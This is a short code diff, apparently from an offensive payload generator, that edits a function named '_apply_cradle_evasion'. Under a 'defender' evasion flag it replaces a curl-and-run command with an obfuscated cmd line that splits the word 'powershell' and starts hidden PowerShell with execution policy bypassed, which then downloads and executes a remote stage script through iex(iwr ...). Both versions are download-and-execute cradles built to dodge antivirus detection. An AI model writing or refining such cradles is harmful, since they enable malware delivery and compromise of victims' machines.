@@ -470,16 +470,15 @@ def _apply_cradle_evasion():
     if _weapon_flags['defender']:
         _remove_stage1_hta()
         _remove_loader_js()
+        _remove_run_cmd()
         if needs_stage0:
             download_url = url.replace('stage1.ps1', 'stage0.ps1')
         else:
             download_url = url
-        (ROOT / 'run.cmd').write_text(_generate_run_cmd(download_url))
-        run_cmd_url = url.replace('stage1.ps1', 'run.cmd')
         new_line = (
             'let PAYLOAD_COMMAND = '
-            f'`cmd /v:on /c "set u={run_cmd_url}'
-            '&set d=curl&!d! -so %TEMP%\\\\r.cmd !u!&%TEMP%\\\\r.cmd"`;'
+            f'`cmd /v:on /c "set p=power&!p!shell -w 1 -ep bypass -c '
+            f"iex((iwr '{download_url}').Content)" + '"`;'
         )
     elif _weapon_flags['lolbin']:
         _remove_loader_js()
